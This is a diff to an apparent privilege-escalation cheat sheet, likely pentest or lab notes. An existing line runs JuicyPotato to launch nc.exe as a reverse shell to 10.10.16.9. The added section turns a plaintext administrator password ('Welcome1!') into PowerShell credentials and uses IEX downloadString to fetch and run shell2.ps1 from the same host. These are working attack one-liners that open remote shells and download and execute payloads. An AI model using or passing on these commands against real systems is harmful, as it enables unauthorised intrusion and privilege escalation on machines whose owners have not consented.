@@ -6,6 +6,14 @@
 .\JuicyPotato.exe -t * -p c:\windows\system32\cmd.exe -a "/c c:\temp\nc.exe 10.10.16.9 80 -e cmd.exe" -l 1337
 ````
 
+# Su administrator with password
+It's bizarre. `su - root pw:Welcome1!` in linux. But have to do another shell for windows
+```
+$passwd = ConvertTo-SecureString 'Welcome1!' -AsPlainText -Force
+$creds = New-Object System.Management.Automation.PSCredential('administrator',$passwd)
+Start-Process -FilePath "powershell" -argumentlist "IEX(New-Object Net.webClient).downloadString('http://10.10.16.9/shell2.ps1')" -Credential $creds
+```
+
 # Links
 https://infosecwriteups.com/privilege-escalation-in-windows-380bee3a2842
 
